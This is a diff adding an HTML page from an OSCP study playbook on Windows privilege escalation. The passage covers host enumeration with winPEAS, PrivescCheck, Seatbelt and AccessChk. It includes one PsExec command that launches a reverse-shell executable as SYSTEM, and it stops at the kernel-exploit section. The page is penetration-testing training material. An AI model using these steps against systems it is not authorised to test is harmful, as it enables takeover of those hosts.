@@ -1,0 +1,1005 @@
+<!DOCTYPE html><html lang="en" class="playbook-page"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width"><script>try { document.documentElement.dataset.playbookTheme = localStorage.getItem('oscp-playbook-theme') || 'original'; } catch { document.documentElement.dataset.playbookTheme = 'original'; }</script><meta name="description" content="A manual OSCP exploitation playbook for Windows, Linux, Active Directory and web applications."><title>Windows Privesc | OSCP Playbook</title><link rel="canonical" href="https://armaanleg3nd.github.io/oscp/playbook/archive/privilege-escalation/windows-privesc/"><link rel="stylesheet" href="/_assets/oscp-playbook.CiqZyZlm.css"></head><body><a class="skip-link" href="#content">Skip to playbook</a><header><button class="pane-toggle left-pane-toggle" type="button" aria-label="Hide track navigation" aria-controls="track-browser" aria-expanded="true">☰</button><a class="brand" href="/oscp/playbook/">OSCP Playbook</a><label class="search-label"><span class="sr-only">Search playbook</span><input id="find" type="search" placeholder="Search methods and commands…" autocomplete="off" aria-controls="results" aria-expanded="false" data-search-index-url="/oscp/playbook/search.json"></label><div class="theme-switch" role="group" aria-label="Playbook theme"><span>Theme</span><button type="button" data-theme-choice="original">Original</button><button type="button" data-theme-choice="hacktricks-light">HackTricks light</button><button type="button" data-theme-choice="hacktricks-dark">HackTricks dark</button></div><a class="library-link" href="/oscp/playbook/reference/">Field reference</a><button class="pane-toggle right-pane-toggle" type="button" aria-label="Hide page contents" aria-controls="page-toc" aria-expanded="true">☷</button></header><div id="search-backdrop" hidden aria-hidden="true"></div><details class="track-browser" id="track-browser" open><summary class="track-toggle">Browse playbook</summary><nav aria-label="Playbook tracks"><a class="nav-home" href="/oscp/playbook/">Overview</a><p class="nav-heading">Current playbook</p><section class="track-branch"><div class="track-row"><button class="track-expander" type="button" aria-label="Toggle Windows privilege escalation sections" aria-controls="track-windows" aria-expanded="false">›</button><a href="/oscp/playbook/windows/">Windows privilege escalation</a></div><div id="track-windows" class="track-children" hidden><a href="/oscp/playbook/windows/#immediate-command-sheet" data-section-link="immediate-command-sheet">Immediate command sheet</a><a href="/oscp/playbook/windows/#vulnerability-index" data-section-link="vulnerability-index">Vulnerability index</a><a href="/oscp/playbook/windows/#step-3-exhaustive-token-privilege-exploitation-whoami-priv" data-section-link="step-3-exhaustive-token-privilege-exploitation-whoami-priv">Step 3: Exhaustive Token Privilege Exploitation (whoami /priv)</a><a href="/oscp/playbook/windows/#step-4-weak-service-permissions-and-imagepath" data-section-link="step-4-weak-service-permissions-and-imagepath">Step 4: Weak service permissions and ImagePath</a><a href="/oscp/playbook/windows/#step-5-scheduled-task-abuse" data-section-link="step-5-scheduled-task-abuse">Step 5: Scheduled-task abuse</a><a href="/oscp/playbook/windows/#step-6-alwaysinstallelevated-autoruns-and-updaters" data-section-link="step-6-alwaysinstallelevated-autoruns-and-updaters">Step 6: AlwaysInstallElevated, autoruns and updaters</a><a href="/oscp/playbook/windows/#step-7-dangerous-privileges-and-protected-files" data-section-link="step-7-dangerous-privileges-and-protected-files">Step 7: Dangerous privileges and protected files</a><a href="/oscp/playbook/windows/#step-8-credential-hunting" data-section-link="step-8-credential-hunting">Step 8: Credential hunting</a><a href="/oscp/playbook/windows/#step-9-vulnerable-software-and-kernel-candidates" data-section-link="step-9-vulnerable-software-and-kernel-candidates">Step 9: Vulnerable software and kernel candidates</a><a href="/oscp/playbook/windows/#filtered-administrator-and-uac" data-section-link="filtered-administrator-and-uac">Filtered administrator and UAC</a><a href="/oscp/playbook/windows/#operating-checks" data-section-link="operating-checks">Operating checks</a><a href="/oscp/playbook/windows/#exam-boundary" data-section-link="exam-boundary">Exam boundary</a></div></section><section class="track-branch"><div class="track-row"><button class="track-expander" type="button" aria-label="Toggle Linux privilege escalation sections" aria-controls="track-linux" aria-expanded="false">›</button><a href="/oscp/playbook/linux/">Linux privilege escalation</a></div><div id="track-linux" class="track-children" hidden><a href="/oscp/playbook/linux/#command-sheet" data-section-link="command-sheet">Command sheet</a><a href="/oscp/playbook/linux/#finding--action" data-section-link="finding--action">Finding → action</a><a href="/oscp/playbook/linux/#step-1--sudo-and-doas" data-section-link="step-1--sudo-and-doas">Step 1 — sudo and doas</a><a href="/oscp/playbook/linux/#step-2--suidsgid-capabilities-and-acls" data-section-link="step-2--suidsgid-capabilities-and-acls">Step 2 — SUID/SGID, capabilities and ACLs</a><a href="/oscp/playbook/linux/#step-3--cron-systemd-and-privileged-consumers" data-section-link="step-3--cron-systemd-and-privileged-consumers">Step 3 — cron, systemd and privileged consumers</a><a href="/oscp/playbook/linux/#step-4--secrets-and-writable-inputs" data-section-link="step-4--secrets-and-writable-inputs">Step 4 — secrets and writable inputs</a><a href="/oscp/playbook/linux/#step-5--containers-and-nfs" data-section-link="step-5--containers-and-nfs">Step 5 — containers and NFS</a><a href="/oscp/playbook/linux/#step-6--kernel-and-application-candidates" data-section-link="step-6--kernel-and-application-candidates">Step 6 — kernel and application candidates</a><a href="/oscp/playbook/linux/#step-7--restricted-shell" data-section-link="step-7--restricted-shell">Step 7 — restricted shell</a><a href="/oscp/playbook/linux/#proof-and-next-action" data-section-link="proof-and-next-action">Proof and next action</a><a href="/oscp/playbook/linux/#quick-source-links" data-section-link="quick-source-links">Quick source links</a></div></section><section class="track-branch"><div class="track-row"><button class="track-expander" type="button" aria-label="Toggle Active Directory sections" aria-controls="track-active-directory" aria-expanded="false">›</button><a href="/oscp/playbook/active-directory/">Active Directory</a></div><div id="track-active-directory" class="track-children" hidden><a href="/oscp/playbook/active-directory/#index" data-section-link="index">Index</a><a href="/oscp/playbook/active-directory/#tools" data-section-link="tools">Tools</a><a href="/oscp/playbook/active-directory/#domain-enumeration" data-section-link="domain-enumeration">Domain Enumeration</a><a href="/oscp/playbook/active-directory/#local-privilege-escalation" data-section-link="local-privilege-escalation">Local Privilege Escalation</a><a href="/oscp/playbook/active-directory/#lateral-movement" data-section-link="lateral-movement">Lateral Movement</a><a href="/oscp/playbook/active-directory/#domain-privilege-escalation" data-section-link="domain-privilege-escalation">Domain Privilege Escalation</a><a href="/oscp/playbook/active-directory/#domain-persistence" data-section-link="domain-persistence">Domain Persistence</a><a href="/oscp/playbook/active-directory/#cross-forest-attacks" data-section-link="cross-forest-attacks">Cross Forest Attacks</a></div></section><section class="track-branch"><div class="track-row"><button class="track-expander" type="button" aria-label="Toggle Web applications sections" aria-controls="track-web" aria-expanded="false">›</button><a href="/oscp/playbook/web/">Web applications</a></div><div id="track-web" class="track-children" hidden><a href="/oscp/playbook/web/#immediate-command-sheet" data-section-link="immediate-command-sheet">Immediate command sheet</a><a href="/oscp/playbook/web/#step-2-authorization-idor-and-functions" data-section-link="step-2-authorization-idor-and-functions">Step 2: Authorization, IDOR and functions</a><a href="/oscp/playbook/web/#step-3-sql-injection" data-section-link="step-3-sql-injection">Step 3: SQL injection</a><a href="/oscp/playbook/web/#step-4-command-injection" data-section-link="step-4-command-injection">Step 4: Command injection</a><a href="/oscp/playbook/web/#step-5-upload-put-and-cms" data-section-link="step-5-upload-put-and-cms">Step 5: Upload, PUT and CMS</a><a href="/oscp/playbook/web/#step-6-traversal-and-file-inclusion" data-section-link="step-6-traversal-and-file-inclusion">Step 6: Traversal and file inclusion</a><a href="/oscp/playbook/web/#step-7-server-side-fetches-and-parsers" data-section-link="step-7-server-side-fetches-and-parsers">Step 7: Server-side fetches and parsers</a><a href="/oscp/playbook/web/#step-8-browser-side-attacks" data-section-link="step-8-browser-side-attacks">Step 8: Browser-side attacks</a><a href="/oscp/playbook/web/#step-9-tokens-apis-and-protocols" data-section-link="step-9-tokens-apis-and-protocols">Step 9: Tokens, APIs and protocols</a><a href="/oscp/playbook/web/#step-10-product-specific-paths" data-section-link="step-10-product-specific-paths">Step 10: Product-specific paths</a><a href="/oscp/playbook/web/#step-11-re-enumerate-after-a-confirmed-result" data-section-link="step-11-re-enumerate-after-a-confirmed-result">Step 11: Re-enumerate after a confirmed result</a></div></section><a class="nav-heading nav-heading-link" href="/oscp/playbook/reference/">Field reference</a><section class="track-branch"><div class="track-row"><button class="track-expander" type="button" aria-label="Toggle Network Scan pages" aria-controls="imported-track-network-scan" aria-expanded="false">›</button><a href="/oscp/playbook/reference/network-scan/">Network Scan</a></div><div id="imported-track-network-scan" class="track-children" hidden></div></section><section class="track-branch"><div class="track-row"><button class="track-expander" type="button" aria-label="Toggle Services Exploitation pages" aria-controls="imported-track-services-exploitation" aria-expanded="false">›</button><a href="/oscp/playbook/reference/services-exploitation/">Services Exploitation</a></div><div id="imported-track-services-exploitation" class="track-children" hidden><a href="/oscp/playbook/reference/services-exploitation/21-ftp/">21 - FTP</a><a href="/oscp/playbook/reference/services-exploitation/25-465-587-smtp/">25, 465, 587 - SMTP</a><a href="/oscp/playbook/reference/services-exploitation/53-dns/">53 - DNS</a><a href="/oscp/playbook/reference/services-exploitation/88-kerberos/">88 - Kerberos</a><a href="/oscp/playbook/reference/services-exploitation/80-443-http-s/">80, 443 - HTTP/S</a><a href="/oscp/playbook/reference/services-exploitation/110-995-pop/">110, 995 - POP</a><a href="/oscp/playbook/reference/services-exploitation/111-nfs-rpc/">111 - NFS/RPC</a><a href="/oscp/playbook/reference/services-exploitation/135-593-msrpc/">135, 593 - MSRPC</a><a href="/oscp/playbook/reference/services-exploitation/139-445-smb/">139, 445 - SMB</a><a href="/oscp/playbook/reference/services-exploitation/143-993-imap/">143, 993 - IMAP</a><a href="/oscp/playbook/reference/services-exploitation/161-snmp/">161 - SNMP</a><a href="/oscp/playbook/reference/services-exploitation/389-636-3268-3269-ldap/">389, 636, 3268, 3269 - LDAP</a><a href="/oscp/playbook/reference/services-exploitation/3306-mysql/">3306 - Mysql</a><a href="/oscp/playbook/reference/services-exploitation/5432-postgres/">5432 - Postgres</a><a href="/oscp/playbook/reference/services-exploitation/27017-mongodb/">27017 - MongoDB</a></div></section><section class="track-branch"><div class="track-row"><button class="track-expander" type="button" aria-label="Toggle Brute Forcing pages" aria-controls="imported-track-brute-forcing" aria-expanded="false">›</button><a href="/oscp/playbook/reference/brute-forcing/">Brute Forcing</a></div><div id="imported-track-brute-forcing" class="track-children" hidden></div></section><section class="track-branch"><div class="track-row"><button class="track-expander" type="button" aria-label="Toggle Transfer Files pages" aria-controls="imported-track-transfer-files" aria-expanded="false">›</button><a href="/oscp/playbook/reference/transfer-files/">Transfer Files</a></div><div id="imported-track-transfer-files" class="track-children" hidden><a href="/oscp/playbook/reference/transfer-files/windows-downloads/">Windows Downloads</a><a href="/oscp/playbook/reference/transfer-files/windows-uploads/">Windows Uploads</a></div></section><section class="track-branch"><div class="track-row"><button class="track-expander" type="button" aria-label="Toggle Shells pages" aria-controls="imported-track-shells" aria-expanded="false">›</button><a href="/oscp/playbook/reference/shells/">Shells</a></div><div id="imported-track-shells" class="track-children" hidden><a href="/oscp/playbook/reference/shells/reverse-bind-shells/">Reverse/Bind Shells</a><a href="/oscp/playbook/reference/shells/web-shells/">Web Shells</a></div></section><section class="track-branch"><div class="track-row"><button class="track-expander" type="button" aria-label="Toggle Extra tools to obtain pages" aria-controls="imported-track-tools" aria-expanded="false">›</button><a href="/oscp/playbook/reference/tools/">Extra tools to obtain</a></div><div id="imported-track-tools" class="track-children" hidden></div></section><section class="track-branch"><div class="track-row"><button class="track-expander" type="button" aria-label="Toggle Public exploit finder pages" aria-controls="imported-track-public-exploit-finder" aria-expanded="false">›</button><a href="/oscp/playbook/reference/public-exploit-finder/">Public exploit finder</a></div><div id="imported-track-public-exploit-finder" class="track-children" hidden></div></section><a class="nav-heading nav-heading-link" href="/oscp/playbook/archive/">Archive</a><section class="track-branch"><div class="track-row"><button class="track-expander" type="button" aria-label="Toggle Web Application Attacks pages" aria-controls="imported-track-web-application-attacks" aria-expanded="false">›</button><a href="/oscp/playbook/archive/web-application-attacks/">Web Application Attacks</a></div><div id="imported-track-web-application-attacks" class="track-children" hidden><a href="/oscp/playbook/archive/web-application-attacks/sql-injection/">SQL Injection</a><a href="/oscp/playbook/archive/web-application-attacks/file-inclusion-vulnerabilty/">File Inclusion Vulnerabilty</a><a href="/oscp/playbook/archive/web-application-attacks/command-injection/">Command Injection</a><a href="/oscp/playbook/archive/web-application-attacks/client-side-attacks/">Client-Side Attacks</a></div></section><section class="track-branch"><div class="track-row"><button class="track-expander" type="button" aria-label="Toggle Privilege Escalation pages" aria-controls="imported-track-privilege-escalation" aria-expanded="true">›</button><a href="/oscp/playbook/archive/privilege-escalation/">Privilege Escalation</a></div><div id="imported-track-privilege-escalation" class="track-children"><a href="/oscp/playbook/archive/privilege-escalation/manual-enumeration/">Manual Enumeration</a><a class="nested-child" href="/oscp/playbook/archive/privilege-escalation/manual-enumeration/windows-enumeration/">Windows Enumeration</a><a class="nested-child" href="/oscp/playbook/archive/privilege-escalation/manual-enumeration/linux-enumeration/">Linux Enumeration</a><a href="/oscp/playbook/archive/privilege-escalation/windows-privesc/" aria-current="page">Windows Privesc</a><a href="/oscp/playbook/archive/privilege-escalation/linux-privesc/">Linux Privesc</a></div></section><section class="track-branch"><div class="track-row"><button class="track-expander" type="button" aria-label="Toggle Active Directory pages" aria-controls="imported-track-active-directory" aria-expanded="false">›</button><a href="/oscp/playbook/archive/active-directory/">Active Directory</a></div><div id="imported-track-active-directory" class="track-children" hidden><a href="/oscp/playbook/archive/active-directory/ad-manual-enumeration/">AD Manual Enumeration</a><a href="/oscp/playbook/archive/active-directory/ad-automatic-enumeration/">AD Automatic Enumeration</a><a href="/oscp/playbook/archive/active-directory/ad-authentication/">AD Authentication</a><a href="/oscp/playbook/archive/active-directory/ad-lateral-movement/">AD Lateral Movement</a><a href="/oscp/playbook/archive/active-directory/ad-attacking-kerberos/">AD Attacking Kerberos</a><a href="/oscp/playbook/archive/active-directory/hash-cracking-techniques/">Hash Cracking Techniques</a></div></section><a class="nav-home" href="/oscp/playbook/archive/misc/">Study guides</a></nav></details><main id="content"><div id="search-status" class="sr-only" role="status" aria-live="polite" aria-atomic="true"></div><div id="results" hidden role="region" aria-label="Playbook search results"></div><p class="breadcrumb"><a href="/oscp/playbook/">Playbook</a> / <a href="/oscp/playbook/archive/">Archive</a> / Windows Privesc</p><p class="snapshot-note"><strong>Archived NSTSec note.</strong> This page preserves the November 15 version. Use the <a href="/oscp/playbook/windows/">current playbook track</a> for the main procedure and current exam boundaries. <a href="/oscp/playbook/linux/">Linux track</a>.</p><details class="mobile-page-toc"><summary>On this page</summary><nav aria-label="Current page contents"><a class="toc-parent" href="#first-pass-choose-a-finding-to-verify">First pass: choose a finding to verify</a><a class="toc-parent" href="#automated-first-pass-winpeas">Automated first pass: winPEAS</a><a class="toc-parent" href="#privesccheck-alternative-permissionconfiguration-assessment">PrivescCheck: alternative permission/configuration assessment</a><a class="toc-parent" href="#seatbelt-retain-focused-user-artifact-checks">Seatbelt: retain focused user-artifact checks</a><a class="toc-parent" href="#accesschk-validate-the-exact-object">AccessChk: validate the exact object</a><a class="toc-parent" href="#from-admin-to-system">From ADMIN to SYSTEM</a><a class="toc-parent" href="#finding-kernel-exploits">Finding Kernel Exploits</a><a class="toc-child" href="#windows-exploit-suggester">Windows Exploit Suggester</a><a class="toc-parent" href="#service-exploits">Service Exploits</a><a class="toc-child" href="#insecure-service-permissions">Insecure Service Permissions</a><a class="toc-child" href="#unquoted-service-path">Unquoted Service Path</a><a class="toc-child" href="#weak-registry-permissions">Weak Registry Permissions</a><a class="toc-child" href="#insecure-service-executables">Insecure Service Executables</a><a class="toc-child" href="#dll-hijacking">DLL Hijacking</a><a class="toc-parent" href="#registry-exploits-">Registry Exploits </a><a class="toc-child" href="#autoruns">AutoRuns</a><a class="toc-child" href="#alwaysinstallelevated">AlwaysInstallElevated</a><a class="toc-parent" href="#passwords">Passwords</a><a class="toc-child" href="#saved-credentials">Saved Credentials</a><a class="toc-child" href="#searching-for-configuration-files">Searching for Configuration Files</a><a class="toc-child" href="#samsystem-files">SAM/SYSTEM Files</a><a class="toc-child" href="#passing-the-hash">Passing the Hash</a><a class="toc-parent" href="#scheduled-tasks">Scheduled Tasks</a><a class="toc-parent" href="#insecure-gui-apps-citrix-method">Insecure GUI Apps (Citrix Method)</a><a class="toc-parent" href="#startup-apps">Startup Apps</a><a class="toc-parent" href="#installed-applications">Installed Applications</a><a class="toc-parent" href="#hot-potato">Hot Potato</a><a class="toc-parent" href="#service-accounts-rotten-potato--juicy-potato">Service Accounts (Rotten Potato / Juicy Potato)</a><a class="toc-child" href="#rotten-potato">Rotten Potato</a><a class="toc-child" href="#juicy-potato">Juicy Potato</a><a class="toc-child" href="#seimpersonateprivilege">SeImpersonatePrivilege</a><a class="toc-parent" href="#port-forwarding">Port Forwarding</a><a class="toc-parent" href="#getsystem-named-pipes--token-duplication">getsystem (Named Pipes &amp; Token Duplication)</a><a class="toc-child" href="#access-tokens">Access Tokens</a><a class="toc-child" href="#token-duplication">Token Duplication</a><a class="toc-child" href="#named-pipes">Named Pipes</a><a class="toc-child" href="#getsystem">getsystem</a><a class="toc-parent" href="#user-privileges">User Privileges</a><a class="toc-child" href="#seassignprimarytokenprivilege">SeAssignPrimaryTokenPrivilege</a><a class="toc-child" href="#sebackupprivilege">SeBackupPrivilege</a><a class="toc-child" href="#serestoreprivilege">SeRestorePrivilege</a><a class="toc-child" href="#setakeownershipprivilege">SeTakeOwnershipPrivilege</a><a class="toc-child" href="#other-privileges-more-advanced">Other Privileges (More Advanced)</a><a class="toc-parent" href="#uac-bypass">UAC BYPASS</a><a class="toc-child" href="#eventviewer-uacbypass">EventViewer-UACBypass</a><a class="toc-parent" href="#prepare-tools-used-on-this-page">Prepare tools used on this page</a></nav></details><article><h1 id="windows-privesc">Windows Privesc</h1>
+<h2 id="first-pass-choose-a-finding-to-verify">First pass: choose a finding to verify</h2>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="cmd"><code><span class="line"><span style="color:#D73A49">whoami</span><span style="color:#24292E"> /all</span></span>
+<span class="line"><span style="color:#D73A49">hostname</span></span>
+</code></pre>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="powershell"><code><span class="line"><span style="color:#005CC5">Get-CimInstance</span><span style="color:#24292E"> Win32_Service </span><span style="color:#D73A49">|</span><span style="color:#005CC5"> Select-Object</span><span style="color:#24292E"> Name</span><span style="color:#D73A49">,</span><span style="color:#24292E">StartName</span><span style="color:#D73A49">,</span><span style="color:#24292E">State</span><span style="color:#D73A49">,</span><span style="color:#24292E">PathName</span></span>
+<span class="line"><span style="color:#005CC5">Get-CimInstance</span><span style="color:#24292E"> Win32_Process </span><span style="color:#D73A49">|</span><span style="color:#005CC5"> Select-Object</span><span style="color:#24292E"> ProcessId</span><span style="color:#D73A49">,</span><span style="color:#24292E">Name</span><span style="color:#D73A49">,</span><span style="color:#24292E">ExecutablePath</span><span style="color:#D73A49">,</span><span style="color:#24292E">CommandLine</span></span>
+</code></pre>
+<p>For a service finding, establish the account, the controlled object and the next start trigger:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="cmd"><code><span class="line"><span style="color:#24292E">sc.exe qc SERVICE</span></span>
+<span class="line"><span style="color:#24292E">sc.exe sdshow SERVICE</span></span>
+<span class="line"><span style="color:#D73A49">icacls</span><span style="color:#032F62"> "C:\Path\To\service.exe"</span></span>
+<span class="line"><span style="color:#D73A49">icacls</span><span style="color:#032F62"> "C:\Path\To"</span></span>
+</code></pre>
+<p>File permissions and service-control permissions are separate. An unquoted path needs an earlier executable candidate you can create and a higher-privileged launch. A user-logon autorun may run only as that user. Replacing the file on disk does not replace the running process; plan how the service will legitimately start again. Preserve the original and restore it if staging fails.</p>
+<p>An enabled impersonation privilege is a lead: check the selected method's OS, service and trigger requirements. Administrator group membership at medium integrity is not an elevated token. Verify the resulting identity with <code>whoami /all</code>, then use the <a href="/oscp/playbook/reference/shells/#capture-proof-and-retain-reproduction-steps">proof/evidence checkpoint</a>.</p>
+<details id="note-option-1">
+<summary>Collect current-host context with our native helper</summary>
+<p>Copy the entire <a href="https://github.com/ArmaanLeg3nd/OSCP-Exploitation-Reference/tree/main/scripts/ad-map">scripts/ad-map directory</a>, including <code>ADMap.psm1</code>, to a writable local working directory. Preserve the <code>scripts/ad-map</code> layout and run from the directory containing <code>scripts</code>, in Windows PowerShell 5.1:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="powershell"><code><span class="line"><span style="color:#24292E">.</span><span style="color:#005CC5">\scripts\ad-map\Get-HostSurface.ps1</span><span style="color:#D73A49"> -</span><span style="color:#24292E">OutputDirectory </span><span style="color:#032F62">"</span><span style="color:#24292E">$</span><span style="color:#005CC5">env:</span><span style="color:#24292E">LOCALAPPDATA</span><span style="color:#032F62">\ADMap\host-pass1"</span><span style="color:#D73A49"> -</span><span style="color:#24292E">SummaryLimit </span><span style="color:#005CC5">8</span></span>
+</code></pre>
+<p>The output directory must be new and local. Read <code>next-checks.md</code>, <code>host-surface.json</code> and <code>queries.csv</code>. <code>[SUMMARY]</code> lists candidate clues and explicit gaps; failed service/process/listener checks may reflect access restrictions, not absent services. Join listener PID to process/service identity and validate the specific path/permissions manually. RDP registry flags alone do not establish RDP access. Host collection stays on the current machine; it does not probe other hosts. <a href="https://github.com/ArmaanLeg3nd/OSCP-Exploitation-Reference/tree/main/scripts/ad-map">Native helper source</a>.</p>
+</details>
+<p><a id="winpeas-recommended"></a></p>
+<h2 id="automated-first-pass-winpeas">Automated first pass: winPEAS</h2>
+<p>Transfer a reviewed <a href="https://github.com/peass-ng/PEASS-ng">winPEAS</a> executable matching the host architecture. From a writable private working directory:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="powershell"><code><span class="line"><span style="color:#24292E">cmd </span><span style="color:#D73A49">/</span><span style="color:#24292E">c </span><span style="color:#032F62">".\winPEASx64.exe notcolor > winpeas.txt 2>&#x26;1"</span></span>
+<span class="line"><span style="color:#005CC5">Get-Content</span><span style="color:#24292E"> .\winpeas.txt</span></span>
+</code></pre>
+<p>The native shell captures both output streams, including denied checks, without PowerShell treating native stderr as a terminating error. Read skipped/denied checks as gaps. Use services, tasks, permissions and credential-location findings to choose a specific check. Verify the current token, controlled object, privileged consumer and trigger; a red/yellow finding is not proof of elevation. No console registry change is needed.</p>
+<p>This replaces the routine sequence of winPEAS plus every other broad Windows collector. It does not replace service/file ACL checks or the escalation procedures below.</p>
+<details id="note-option-2">
+<summary>Collect only the missing system/user context</summary>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="powershell"><code><span class="line"><span style="color:#24292E">cmd </span><span style="color:#D73A49">/</span><span style="color:#24292E">c </span><span style="color:#032F62">".\winPEASx64.exe notcolor systeminfo userinfo > winpeas-context.txt 2>&#x26;1"</span></span>
+<span class="line"><span style="color:#005CC5">Get-Content</span><span style="color:#24292E"> .\winpeas</span><span style="color:#D73A49">-</span><span style="color:#24292E">context.txt</span></span>
+</code></pre>
+<p>These are current upstream check categories, not the older <code>quiet cmd fast</code> flags. Use a focused run when this information is missing; do not repeat the full inventory. Other categories need the matching build's documented names. <a href="https://github.com/peass-ng/PEASS-ng/tree/master/winPEAS/winPEASexe">winPEAS options</a>.</p>
+</details>
+<h2 id="privesccheck-alternative-permissionconfiguration-assessment">PrivescCheck: alternative permission/configuration assessment</h2>
+<p>Choose <a href="https://github.com/itm4n/PrivescCheck">PrivescCheck</a> if winPEAS cannot run, or if a specific configuration question remains. Run in the low-privilege context you are assessing; elevated runs skip many vulnerability checks.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="powershell"><code><span class="line"><span style="color:#D73A49">.</span><span style="color:#24292E"> .\PrivescCheck.ps1</span></span>
+<span class="line"><span style="color:#005CC5">Invoke-PrivescCheck</span><span style="color:#D73A49"> -</span><span style="color:#24292E">Report TXT</span><span style="color:#D73A49">,</span><span style="color:#24292E">HTML </span><span style="color:#D73A49">-</span><span style="color:#24292E">FilePath .\privesc</span><span style="color:#D73A49">-</span><span style="color:#24292E">check</span></span>
+</code></pre>
+<p>Read the TXT/HTML report, select a finding and validate it. Use <code>-Extended</code> only when its additional inventory addresses a gap. Do not add Audit/Risky categories or force an elevated assessment as a default. This is not a required second scan after winPEAS.</p>
+<details id="note-option-3">
+<summary>Request extended inventory for a specific missing question</summary>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="powershell"><code><span class="line"><span style="color:#D73A49">.</span><span style="color:#24292E"> .\PrivescCheck.ps1</span></span>
+<span class="line"><span style="color:#005CC5">Invoke-PrivescCheck</span><span style="color:#D73A49"> -</span><span style="color:#24292E">Extended </span><span style="color:#D73A49">-</span><span style="color:#24292E">Report TXT</span><span style="color:#D73A49">,</span><span style="color:#24292E">HTML </span><span style="color:#D73A49">-</span><span style="color:#24292E">FilePath .\privesc</span><span style="color:#D73A49">-</span><span style="color:#24292E">extended</span></span>
+</code></pre>
+<p>Obtain the standalone script from the <a href="https://github.com/itm4n/PrivescCheck/releases">official releases</a>. Read the TXT/HTML reports and console for skipped or blocked checks. An elevated assessment may skip vulnerability checks; use the intended lower-privilege context rather than adding <code>-Force</code> by default. No report is not a clean assessment, and the command does not change execution policy.</p>
+</details>
+<p><a id="seatbelt"></a></p>
+<h2 id="seatbelt-retain-focused-user-artifact-checks">Seatbelt: retain focused user-artifact checks</h2>
+<p><a href="https://github.com/GhostPack/Seatbelt">Seatbelt</a> is retained for a concrete missing user-artifact question, rather than another <code>all</code> pass:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="powershell"><code><span class="line"><span style="color:#24292E">.\</span><span style="color:#005CC5">Seatbelt.exe</span><span style="color:#24292E"> WindowsCredentialFiles WindowsVault </span><span style="color:#D73A49">-</span><span style="color:#24292E">outputfile</span><span style="color:#D73A49">=</span><span style="color:#032F62">"C:\Evidence\seatbelt.json"</span></span>
+</code></pre>
+<p>Create/use an existing writable <code>C:\Evidence</code> directory first. Credential files can be encrypted DPAPI blobs; their presence is not a recovered password. Access depends on the execution identity. Select other checks from the upstream command list only when needed.</p>
+<p><a id="accesschkexe"></a></p>
+<h2 id="accesschk-validate-the-exact-object">AccessChk: validate the exact object</h2>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="cmd"><code><span class="line"><span style="color:#24292E">accesschk.exe -accepteula -nobanner -v -w </span><span style="color:#032F62">"USER"</span><span style="color:#032F62"> "C:\Path\To\OBJECT"</span></span>
+<span class="line"><span style="color:#24292E">accesschk.exe -accepteula -nobanner -v -w -c </span><span style="color:#032F62">"USER"</span><span style="color:#24292E"> SERVICE</span></span>
+</code></pre>
+<p>File/directory and service rights are separate. Review applicable groups, deny effects and integrity restrictions. Use the current trusted <a href="https://learn.microsoft.com/en-us/sysinternals/downloads/accesschk">Sysinternals AccessChk</a>; an old build is not inherently required for unattended EULA acceptance.</p>
+<details id="note-option-4">
+<summary>Fallback common permission checks: choose PowerUp or SharpUp</summary>
+<p>If the primary collector is unavailable, choose the available execution context:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="powershell"><code><span class="line"><span style="color:#D73A49">.</span><span style="color:#24292E"> .\PowerUp.ps1</span></span>
+<span class="line"><span style="color:#005CC5">Invoke-AllChecks</span></span>
+</code></pre>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="cmd"><code><span class="line"><span style="color:#24292E">SharpUp.exe audit</span></span>
+</code></pre>
+<p><a href="https://github.com/PowerShellMafia/PowerSploit/tree/master/Privesc">PowerUp</a> is PowerShell; <a href="https://github.com/GhostPack/SharpUp">SharpUp</a> ports common checks to C#, not every PowerUp function. <code>audit</code> forces checks without relying on the preliminary integrity/elevation decision. Neither is an automatic follow-up to a successful winPEAS pass. Specific manual/abuse functions in a procedure still require their owning tool; replacing enumeration does not replace exploitation.</p>
+</details>
+<h2 id="from-admin-to-system"><mark style="color:red;">From ADMIN to SYSTEM</mark></h2>
+<p>To escalate from an admin user to full SYSTEM privileges, you can use the <a href="https://learn.microsoft.com/en-us/sysinternals/downloads/psexec">PsExec </a>tool from Windows Sysinternals.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\PsExec64.exe -accepteula -i -s C:\PrivEsc\reverse.exe</span></span>
+</code></pre>
+<h2 id="finding-kernel-exploits"><mark style="color:red;">Finding Kernel Exploits</mark></h2>
+<p>Establish the exact OS build, architecture and installed updates before selecting a kernel exploit. Missing-patch reports generate candidates; verify supersedence, affected configuration and exploit prerequisites. Kernel exploits can crash the host. For search websites and collected source links, open the <a href="/oscp/playbook/reference/public-exploit-finder/">Public exploit finder</a>.</p>
+<h3 id="windows-exploit-suggester"><mark style="color:blue;">Windows Exploit Suggester</mark></h3>
+<p>Use <a href="https://github.com/bitsadmin/wesng">WES-NG</a> on Kali to analyze saved host information. On the Windows target, from a writable working directory:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="cmd"><code><span class="line"><span style="color:#D73A49">systeminfo</span><span style="color:#D73A49"> ></span><span style="color:#24292E"> systeminfo.txt</span></span>
+</code></pre>
+<p>Transfer the file using the <a href="/oscp/playbook/reference/transfer-files/">existing transfer procedure</a>. From a reviewed WES-NG checkout on Kali, update its definitions and list elevation candidates with known public exploit references:</p>
